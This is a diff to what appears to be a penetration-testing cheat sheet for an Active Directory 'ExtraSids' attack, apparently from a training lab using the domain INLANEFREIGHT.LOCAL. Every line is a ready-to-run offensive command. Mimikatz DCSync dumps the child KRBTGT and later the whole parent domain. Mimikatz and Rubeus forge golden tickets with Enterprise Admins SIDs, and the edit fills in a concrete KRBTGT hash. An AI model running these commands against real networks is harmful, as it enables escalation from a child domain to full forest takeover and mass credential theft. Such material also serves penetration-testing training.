@@ -249,8 +249,8 @@ EXTRASIDS ATTACK WORKFLOW
 | **Get Child SID** | `Get-DomainSID` |
 | **Get Parent EA SID** | `Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" \| Select objectsid` |
 | **Dump Child KRBTGT** | `mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt` |
-| **Mimikatz ExtraSids** | `kerberos::golden /user:hacker /domain:child.local /sid:<child_sid> /krbtgt:<hash> /sids:<parent_ea_sid> /ptt` |
-| **Rubeus ExtraSids** | `.\Rubeus.exe golden /rc4:<hash> /domain:child.local /sid:<child_sid> /sids:<parent_ea_sid> /user:hacker /ptt` |
+| **Mimikatz ExtraSids** | `kerberos::golden /user:hacker /domain:child.local /sid:<child_sid> /krbtgt:2b576acbe6bcfda7294d6bd18041b8fe /sids:<parent_ea_sid> /ptt` |
+| **Rubeus ExtraSids** | `.\Rubeus.exe golden /rc4:2b576acbe6bcfda7294d6bd18041b8fe /domain:child.local /sid:<child_sid> /sids:<parent_ea_sid> /user:hacker /ptt` |
 | **Verify Ticket** | `klist` |
 | **Access Parent Share** | `ls \\<parent-dc>\c$` |
 | **DCSync Parent** | `mimikatz # lsadump::dcsync /domain:INLANEFREIGHT.LOCAL /all` |
